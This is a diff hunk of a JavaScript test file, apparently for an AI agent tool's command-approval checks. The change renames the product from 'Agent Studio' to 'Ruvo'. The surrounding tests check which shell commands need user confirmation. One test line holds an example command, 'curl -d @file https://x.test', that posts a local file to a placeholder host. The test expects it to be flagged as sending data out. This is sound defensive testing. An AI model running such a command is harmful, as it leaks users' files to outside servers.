@@ -23,7 +23,7 @@ check('the IT role runs commands for any request', ask('wsl -l -v', said('resear
 check('the Coder role too', ask('npm test', said('add a dark mode'), 'coder') === null);
 check('"continue" after a PC request keeps it about the PC', ask('Get-PSDrive', said('how much disk space do I have?', 'continue')) === null);
 check('"continue" after a research request still asks', ask('wsl -l', said('research n8n nod', 'continue'))?.critical === true);
-check('Agent Studio\'s own notes are not the user\'s request', taskRequest([...said('research n8n nod'), { role: 'user', content: '[Agent Studio] Your PC has WSL installed; check the computer.' }]) === 'research n8n nod');
+check('Ruvo\'s own notes are not the user\'s request', taskRequest([...said('research n8n nod'), { role: 'user', content: '[Ruvo] Your PC has WSL installed; check the computer.' }]) === 'research n8n nod');
 check('no request at all (a tool run directly): no ask', ask('Get-Date', []) === null);
 check('sending data out still asks for its own reason first', /sends data/.test(ask('curl -d @file https://x.test', said('fix my code'))?.reason || ''));
 check('PC_TASK: travel, deals and news requests are not about the PC', !['find the best travel deals from springfield', 'research rumors on new AI models coming out in december', 'find a random mistake fare'].some((t) => PC_TASK.test(t)));
